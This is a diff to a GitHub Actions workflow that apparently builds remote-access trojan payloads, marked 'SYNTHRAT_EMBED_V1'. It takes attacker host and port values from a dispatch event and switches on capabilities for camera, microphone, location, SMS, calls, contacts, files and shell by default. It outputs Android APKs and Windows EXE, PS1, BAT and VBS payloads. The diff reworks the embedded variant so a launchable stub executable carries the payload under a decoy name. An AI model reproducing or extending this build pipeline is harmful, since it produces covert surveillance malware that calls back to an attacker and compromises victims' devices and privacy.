@@ -8,9 +8,8 @@ on:
 jobs:
   # ────────────────────────────────────────────────────────────────────────
   # ANDROID
-  # Runs when:
-  #   - client_payload.payload is missing (legacy 15-key shape), OR
-  #   - client_payload.payload decodes to platform == 'android'
+  # Runs when client_payload.payload is missing (legacy 15-key shape) OR
+  # when client_payload.payload decodes to platform == 'android'
   # ────────────────────────────────────────────────────────────────────────
   build-android:
     runs-on: ubuntu-latest
@@ -38,7 +37,6 @@ jobs:
           import base64, json, os
           blob_b64 = "${{ github.event.client_payload.payload }}"
           if not blob_b64 or blob_b64 == "null":
-              # Legacy shape — fall back to top-level client_payload fields
               data = {
                   "lhost":       "${{ github.event.client_payload.lhost }}",
                   "lport":       "${{ github.event.client_payload.lport }}",
@@ -70,7 +68,7 @@ jobs:
               for k in ["camera","microphone","location","sms","calls","contacts","files","shell"]:
                   v = caps.get(k)
                   if v is None:
-                      v = True   # default on for legacy
+                      v = True
                   f.write(f"PAYLOAD_CAP_{k.upper()}={'true' if v else 'false'}\n")
           print(f"Decoded: platform={platform} variant={data.get('variant','apk')}")
           EOF
@@ -191,7 +189,7 @@ jobs:
         run: |
           $blobB64 = "${{ github.event.client_payload.payload }}"
           if ([string]::IsNullOrWhiteSpace($blobB64) -or $blobB64 -eq 'null') {
-            Write-Host "No payload blob — this is a legacy android dispatch, skipping windows job"
+            Write-Host "No payload blob — legacy android dispatch, skipping windows job"
             "PAYLOAD_PLATFORM=skip" | Out-File -FilePath $env:GITHUB_ENV -Append -Encoding utf8
             exit 0
           }
@@ -213,7 +211,7 @@ jobs:
             'ps1'   { 'ps1' }
             'bat'   { 'bat' }
             'vbs'   { 'vbs' }
-            'embed' { 'dat' }
+            'embed' { 'exe' }
             default { 'exe' }
           }
           $lhost = if ($data.lhost) { $data.lhost } else { '127.0.0.1' }
@@ -273,7 +271,6 @@ jobs:
           [System.IO.File]::WriteAllText((Join-Path $dir "BuildProps.cs"), $content, [System.Text.UTF8Encoding]::new($false))
           Write-Host "Wrote BuildProps.cs (host=$lhost port=$lport)"
 
-      # ── EXE ─────────────────────────────────────────────────────────────
       - name: Build EXE
         if: env.SKIP_WINDOWS != '1' && env.PAYLOAD_VARIANT == 'exe'
         shell: pwsh
@@ -288,7 +285,6 @@ jobs:
           Move-Item $built.FullName "out/$env:PAYLOAD_OUTFILE" -Force
           Get-ChildItem out
 
-      # ── PS1 / BAT / VBS ─────────────────────────────────────────────────
       - name: Build script payload
         if: env.SKIP_WINDOWS != '1' && (env.PAYLOAD_VARIANT == 'ps1' || env.PAYLOAD_VARIANT == 'bat' || env.PAYLOAD_VARIANT == 'vbs')
         shell: pwsh
@@ -307,7 +303,6 @@ jobs:
           }
           Get-ChildItem out
 
-      # ── EMBED ───────────────────────────────────────────────────────────
       - name: Build embedded payload
         if: env.SKIP_WINDOWS != '1' && env.PAYLOAD_VARIANT == 'embed'
         shell: pwsh
@@ -349,25 +344,26 @@ jobs:
           $stubFile = Get-ChildItem out-stub -Filter *.exe | Select-Object -First 1
           if (-not $stubFile) { throw "Stub build failed" }
 
-          # 4. concatenate [decoy][MAGIC][len u64 LE][payload][MAGIC]
+          # 4. concatenate [stub][MAGIC][len u64 LE][payload][MAGIC]
+          #    Stub goes FIRST so the PE header (MZ) is at byte 0 and Windows
+          #    can launch the combined file.
           $magic        = [System.Text.Encoding]::ASCII.GetBytes("SYNTHRAT_EMBED_V1")
           $payloadBytes = [System.IO.File]::ReadAllBytes($payloadFile.FullName)
           $lenBytes     = [BitConverter]::GetBytes([UInt64]$payloadBytes.Length)
-          $decoyBytes   = [System.IO.File]::ReadAllBytes($decoyPath)
+          $stubBytes    = [System.IO.File]::ReadAllBytes($stubFile.FullName)
 
-          $outPath = Join-Path $PWD "out/$($env:PAYLOAD_OUTFILE)"
-          $fs = [System.IO.File]::Open($outPath, 'Create')
+          $stubOutPath = Join-Path $PWD "out/${decoyName}.exe"
+          $fs = [System.IO.File]::Open($stubOutPath, 'Create')
           try {
-            $fs.Write($decoyBytes,   0, $decoyBytes.Length)
+            $fs.Write($stubBytes,    0, $stubBytes.Length)
             $fs.Write($magic,        0, $magic.Length)
             $fs.Write($lenBytes,     0, $lenBytes.Length)
             $fs.Write($payloadBytes, 0, $payloadBytes.Length)
             $fs.Write($magic,        0, $magic.Length)
           } finally { $fs.Close() }
 
-          # also emit stub standalone and inner payload standalone
-          Copy-Item $stubFile.FullName     "out/${decoyName}.exe" -Force
-          Copy-Item $payloadFile.FullName  "out/payload.$embedVar" -Force
+          # Also emit the inner payload standalone for debugging
+          Copy-Item $payloadFile.FullName "out/payload.$embedVar" -Force
 
           Get-ChildItem out
 
